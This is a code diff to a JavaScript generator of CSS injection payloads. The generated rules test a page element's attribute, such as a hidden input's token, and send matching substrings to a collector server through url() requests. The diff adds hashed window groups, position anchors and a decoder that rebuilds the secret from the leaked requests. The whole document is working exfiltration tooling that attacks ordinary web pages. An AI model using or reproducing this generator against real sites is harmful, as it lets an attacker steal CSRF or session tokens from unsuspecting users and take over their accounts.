@@ -1,24 +1,27 @@
 // CSS payload generator. Loaded by public/index.html in the browser and
 // required by the tests in Node so both exercise the same code.
 //
-// For every possible hex window of `windowSize` chars, one rule fires a request
-// if the attribute contains it. Two smaller rule sets leak the first and last
-// ANCHOR_LENGTH chars of the token so the solver knows where it starts and
-// ends. Each rule sets a custom property to a url(), and a single `background`
-// lists them all, so every matching rule becomes one request (except where
-// windows share a property: see WINDOW_SHARE):
+// Every rule tests the attribute for some text and sets a custom property to a
+// url(). A single `background` lists the properties, so each matching rule
+// becomes one request:
 //
-//   GET /abcd    the attribute contains "abcd"
-//   GET /s/ab    the token starts with "ab"
-//   GET /e/ab    the token ends with "ab"
+//   GET /abc     the attribute contains "abc" (non-hex: "aB", case-sensitive)
+//   GET /g/2x    ...at least one of the longer windows in group 2x
+//   GET /s/0a    the token's first char is "a"; /s/1b its second
+//   GET /e/0a    the token's last char but one is "a"; /e/1b its last
 //
-// Non-hex charsets (alphanumeric, base64, base64url) have too many mixed-case
-// windows to probe directly (62^3 = 238k), so they use two smaller sets:
-// case-insensitive windows over the lowercased alphabet (`[href*=abc i]`,
-// 36^3 = 47k) recover the token in lowercase, and case-sensitive 2-char
-// windows containing a letter recover each letter's case:
+// Short windows are leaked one by one. Longer ones say much more about the
+// order of the token, but there are tens of thousands of them, and a rule with
+// its own property and URL costs ~50 bytes against ~14 for one attribute test.
+// So they are spread over groups that share a rule. A long window can only be
+// there if the shorter windows inside it are, which leaves so few possible ones
+// that a group's request nearly always points at a single window. See
+// probePlan() for the sizes and candidateWindows() for the decoding.
 //
-//   GET /c/aB    the attribute contains "aB" (case-sensitive)
+// Non-hex charsets (alphanumeric, base64, base64url) leak every 2-char window
+// with its case. Their 3-char windows are either matched case-insensitively,
+// which takes the fewest bytes, or exactly (`exact`), which takes about 2.5
+// times as many and leaves far fewer tokens ambiguous.
 //
 // A "/" in a leaked chunk is sent as %2F so it stays one path segment.
 (function (root) {
@@ -37,15 +40,10 @@
   };
   const ANCHOR_LENGTH = 2;
   const MAX_LAYERS_PER_BOX = 25000;
-  // Listing a property costs 11 bytes, so targeted 4-char hex windows that
-  // differ only within a block of 4 last chars (abc0-abc3) share one. If a
-  // value contains two of them only the last rule's is requested, which the
-  // solver allows for (maskedWindows). That is rare enough among 16^4 windows
-  // not to affect accuracy up to 64 chars. It does for longer tokens, with
-  // 3-char and non-hex windows, and in blind mode, where the token's length
-  // isn't known either.
-  const WINDOW_SHARE = 4;
-  const MAX_SHARED_LENGTH = 64;
+  // How many requests the long windows are spread over. More groups means fewer
+  // windows sharing one, so fewer that can't be told apart, for ~50 bytes each.
+  const HEX_GROUPS = 4096;
+  const CASED_GROUPS = 8192;
   const PSEUDO_BOXES = ['::before', '::after'];
   const NAME_CHARS = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789_';
 
@@ -109,72 +107,124 @@
     return out;
   }
 
-  const allHex = length => allWindows(HEX, length);
-
   const charsetOf = name => CHARSETS[Object.hasOwn(CHARSETS, name || '') ? name : 'hex'];
   const charsetName = name => (Object.hasOwn(CHARSETS, name || '') ? name : 'hex');
   const windowSizeFor = (charset, size) => {
     const { windows } = charsetOf(charset);
     return windows.includes(Number(size)) ? Number(size) : windows[0];
   };
-  // How many windows share each property in the targeted payload for a config.
-  const windowShare = ({ charset, windowSize, tokenLength = 0 }) =>
-    (charsetName(charset) === 'hex' && windowSizeFor(charset, windowSize) === 4 &&
-      tokenLength <= MAX_SHARED_LENGTH ? WINDOW_SHARE : 1);
-  // The windows that may be in the value without having been requested, because
-  // a later one in the same block was.
-  function maskedWindows(chunks, cs, share) {
-    const leaked = new Set(chunks);
-    const out = new Set();
-    for (const w of leaked) {
-      const last = cs.fold.indexOf(w.slice(-1));
-      for (let i = last - (last % share); i < last; i++) {
-        const masked = w.slice(0, -1) + cs.fold[i];
-        if (!leaked.has(masked)) out.add(masked);
-      }
-    }
-    return out;
-  }
   // Every char a token in this charset can contain.
   const alphabetOf = cs => (cs.cased ? cs.fold + UPPER : cs.fold);
   const isLetter = c => (c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z');
 
-  // The case-sensitive 2-char windows probed for a cased charset: every pair
-  // over the full alphabet that contains a letter (others carry no case).
-  function caseBigrams(cs) {
-    if (!cs.cased) return [];
-    return allWindows(alphabetOf(cs), 2).filter(p => isLetter(p[0]) || isLetter(p[1]));
-  }
+  const foldFor = cs => (cs.cased ? str => str.toLowerCase() : str => str);
 
-  // Count pairs without constructing thousands of strings just to size a
-  // payload or check whether another field fits on a host.
-  function caseBigramCount(cs) {
-    if (!cs.cased) return 0;
-    const alphabet = alphabetOf(cs);
-    const nonletters = [...alphabet].filter(c => !isLetter(c)).length;
-    return alphabet.length ** 2 - nonletters ** 2;
-  }
-
-  // Known text's lowercased windows that the payload would leak, and its case
-  // pairs: the solver treats both as expected leftovers rather than token.
-  function foldWindows(str, cs, k) {
+  // The windows of `str` made only of the alphabet's chars.
+  function windowsIn(str, alphabet, k) {
     const out = new Set();
-    const s = cs.cased ? str.toLowerCase() : str;
-    for (let i = 0; i + k <= s.length; i++) {
-      const w = s.slice(i, i + k);
-      if ([...w].every(c => cs.fold.includes(c))) out.add(w);
+    for (let i = 0; i + k <= str.length; i++) {
+      const w = str.slice(i, i + k);
+      if ([...w].every(c => alphabet.includes(c))) out.add(w);
     }
     return out;
   }
-  function caseBigramsIn(str, cs) {
-    const out = new Set();
-    if (!cs.cased) return out;
+
+  // One-shot mode's alphabet: the union of the non-hex ones, so that one set of
+  // probes covers a value in any charset.
+  const AUTO = { fold: DIGITS + LOWER + '+/=-_', cased: true };
+
+  // What a payload leaks about a value.
+  //   base:   the short windows, one request each
+  //   levels: the longer windows, `groups` requests between them. Each level is
+  //           one char longer than the one before. `ci` ones are lowercased.
+  function probePlan({ charset, windowSize, exact } = {}) {
+    const auto = charset === 'auto';
+    const cs = auto ? AUTO : charsetOf(charset);
     const alphabet = alphabetOf(cs);
-    for (let i = 0; i + 2 <= str.length; i++) {
-      const p = str.slice(i, i + 2);
-      if (alphabet.includes(p[0]) && alphabet.includes(p[1]) && (isLetter(p[0]) || isLetter(p[1]))) out.add(p);
+    const hexLevel = offset => ({ k: 4, alphabet: HEX, ci: false, groups: HEX_GROUPS, offset });
+    if (!cs.cased) {
+      return { cs, base: { k: 3, alphabet }, levels: windowSizeFor(charset, windowSize) === 4 ? [hexLevel(0)] : [] };
     }
-    return out;
+    const levels = [{ k: 3, alphabet: exact ? alphabet : cs.fold, ci: !exact, groups: CASED_GROUPS, offset: 0 }];
+    // 3-char windows leave long hex values ambiguous.
+    if (auto) levels.push(hexLevel(CASED_GROUPS));
+    return { cs, base: { k: 2, alphabet }, levels };
+  }
+
+  // The group a window is in: a hash, so that windows likely to occur together
+  // don't share one more often than chance.
+  function groupOf(w, { alphabet, groups, offset }) {
+    let x = 0;
+    for (const c of w) x = x * alphabet.length + alphabet.indexOf(c);
+    x = Math.imul(x + 1, 0x9e3779b1) >>> 0;
+    x = Math.imul(x ^ (x >>> 15), 0x85ebca6b) >>> 0;
+    return offset + (x >>> 8) % groups;
+  }
+
+  // Every window probe in a plan: { tests: [[op, value, ci]], path }.
+  function windowProbes(plan) {
+    const probes = allWindows(plan.base.alphabet, plan.base.k)
+      .map(w => ({ tests: [['*=', w, false]], path: pathChunk(w) }));
+    for (const level of plan.levels) {
+      const groups = new Map();
+      for (const w of allWindows(level.alphabet, level.k)) {
+        const id = groupOf(w, level);
+        if (!groups.has(id)) groups.set(id, []);
+        groups.get(id).push(['*=', w, level.ci]);
+      }
+      for (const [id, tests] of groups) probes.push({ tests, path: `g/${id.toString(36)}` });
+    }
+    return probes;
+  }
+
+  // Probes for the first (`s`) or last (`e`) ANCHOR_LENGTH chars of a token, one
+  // position at a time: a value only has one of each, so the chars can't be
+  // paired up wrongly, and it takes far fewer rules than a rule per pair.
+  // `tests(chars)` gives the tests for those chars at that end.
+  function anchorProbes(cs, side, tests) {
+    const probes = [];
+    for (let i = 0; i < ANCHOR_LENGTH; i++) {
+      for (const c of cs.fold) {
+        // The char at the very edge of the value needs no neighbour.
+        const edge = side === 's' ? i === 0 : i === ANCHOR_LENGTH - 1;
+        const chars = edge ? [c] : [...cs.fold].map(o => (side === 's' ? o + c : c + o));
+        probes.push({ tests: chars.flatMap(tests), at: `${side}${i}`, path: `${side}/${i}${pathChunk(c)}` });
+      }
+    }
+    return probes;
+  }
+
+  // The longest windows that can be in the value, given the `base` windows and
+  // `groups` that leaked: every shorter window in them leaked, and so did their
+  // group. `units` maps each to what its presence would explain: its group, or
+  // the window itself where windows are leaked one by one. `cs` is the value's
+  // own charset, which is narrower than the plan's for an `auto` payload.
+  function candidateWindows(plan, base, groups, cs = plan.cs) {
+    const own = alphabetOf(cs);
+    const inCharset = w => [...w].every(c => own.includes(c));
+    let windows = [...base].filter(inCharset);
+    let units = new Map(windows.map(w => [w, w]));
+    const hit = new Set(groups);
+    for (const level of plan.levels) {
+      // A level over fewer chars than the charset has can't extend all of it.
+      if (![...cs.fold].every(c => level.alphabet.includes(c))) break;
+      const next = new Map();
+      for (const w of windows) {
+        const from = w.slice(0, -1);
+        if (!next.has(from)) next.set(from, []);
+        next.get(from).push(w.slice(-1));
+      }
+      units = new Map();
+      for (const w of windows) {
+        for (const c of next.get(w.slice(1)) || []) {
+          const longer = level.ci ? (w + c).toLowerCase() : w + c;
+          const id = groupOf(longer, level);
+          if (hit.has(id)) units.set(longer, id);
+        }
+      }
+      windows = [...units.keys()];
+    }
+    return { windows, units };
   }
 
   // A leaked chunk as a URL path segment.
@@ -188,19 +238,13 @@
     return `[${attr}${op}${v}${ci ? (v.startsWith('"') ? 'i' : ' i') : ''}]`;
   }
 
-  // How many probe rules generateCSS emits.
-  function ruleCount(cfg) {
-    const cs = charsetOf(cfg.charset);
-    const k = windowSizeFor(cfg.charset, cfg.windowSize);
-    return cs.fold.length ** k + 2 * cs.fold.length ** ANCHOR_LENGTH + caseBigramCount(cs);
-  }
+  const anyOf = tests => (tests.length > 1 ? `:is(${tests.join(',')})` : tests[0]);
 
   function generateCSS(cfg, server) {
     server = collectorURL(server);
     const { selector, attribute, tag, startContext, endContext, useStartsWith, useEndsWith } = cfg;
-    const cs = charsetOf(cfg.charset);
-    const windowSize = windowSizeFor(cfg.charset, cfg.windowSize || 4);
-    const ci = cs.cased;
+    const plan = probePlan(cfg);
+    const ci = plan.cs.cased;
     // A hidden input can't render its own background, so its requests need
     // another element. Two ways to reach one:
     //   :has() (default): the root, via `html:has(&[...])`. Immune to a hidden
@@ -213,40 +257,27 @@
     const target = !useHas && tag === 'input' ? '+*' : '';
     const rules = [];
     const layers = [];
-    const rule = (op, value, prop, type, chunk, caseless = ci) => {
-      const match = attributeTest(attribute, op, value, caseless);
+    const rule = ({ tests, path }, prop) => {
+      const match = anyOf(tests.map(([op, value, caseless]) => attributeTest(attribute, op, value, caseless)));
       const subject = useHas ? `html:has(&${match})` : `&${match}${target}`;
-      rules.push(`${subject}{--${prop}:url(${server}/${type}${pathChunk(chunk)}),}`);
+      rules.push(`${subject}{--${prop}:url(${server}/${path}),}`);
     };
 
     // Start/end props contain a hyphen, so they can never clash with a
     // shortName() (alphanumeric/underscore) used for the window props.
-    const anchors = allWindows(cs.fold, ANCHOR_LENGTH);
-    for (const a of anchors) {
-      if (useStartsWith) rule('^=', a, 's-', 's/', a);
-      else rule('*=', startContext + a, 's-', 's/', a);
-    }
-    let n = 0;
-    const share = windowShare(cfg);
-    allWindows(cs.fold, windowSize).forEach((w, i) => {
-      if (i % share === 0) layers.push(shortName(n++));
-      rule('*=', w, layers[layers.length - 1], '', w);
+    const anchors = [
+      ...anchorProbes(plan.cs, 's', c => [useStartsWith ? ['^=', c, ci] : ['*=', startContext + c, ci]]),
+      ...anchorProbes(plan.cs, 'e', c => [useEndsWith ? ['$=', c, ci] : ['*=', c + endContext, ci]]),
+    ];
+    for (const probe of anchors) rule(probe, `${probe.at}-`);
+    windowProbes(plan).forEach((probe, i) => {
+      layers.push(shortName(i));
+      rule(probe, layers[i]);
     });
-    // Case pairs are matched case-sensitively (the HTML default for href,
-    // value, content and data-* attributes).
-    for (const p of caseBigrams(cs)) {
-      const prop = shortName(n++);
-      rule('*=', p, prop, 'c/', p, false);
-      layers.push(prop);
-    }
-    for (const a of anchors) {
-      if (useEndsWith) rule('$=', a, 'e-', 'e/', a);
-      else rule('*=', a + endContext, 'e-', 'e/', a);
-    }
 
     // Keep the existing per-box limits even though unmatched probes now vanish.
     // Custom properties are inherited by the pseudo-elements.
-    const all = ['s-', ...layers, 'e-'];
+    const all = [...new Set(anchors.map(a => `${a.at}-`)), ...layers];
     const boxCount = Math.ceil(all.length / MAX_LAYERS_PER_BOX);
     const perBox = Math.ceil(all.length / boxCount);
     // In :has() mode the root hosts the layers (html:has(&) is <html> whenever
@@ -266,9 +297,9 @@
 
   const api = {
     HEX, CHARSETS, ANCHOR_LENGTH, MAX_LAYERS_PER_BOX, PSEUDO_BOXES,
-    shortName, attributeValue, attributeTest, collectorURL, schemeRelative, backgroundList, allHex, allWindows,
-    charsetOf, charsetName, windowSizeFor, windowShare, maskedWindows, alphabetOf, isLetter, caseBigrams, caseBigramCount, foldWindows, caseBigramsIn,
-    pathChunk, ruleCount, generateCSS,
+    shortName, attributeValue, attributeTest, collectorURL, schemeRelative, backgroundList, allWindows,
+    charsetOf, charsetName, windowSizeFor, alphabetOf, isLetter, foldFor, windowsIn, pathChunk, anyOf,
+    probePlan, groupOf, windowProbes, anchorProbes, candidateWindows, generateCSS,
   };
   if (typeof module !== 'undefined' && module.exports) module.exports = api;
   else Object.assign(root, api);
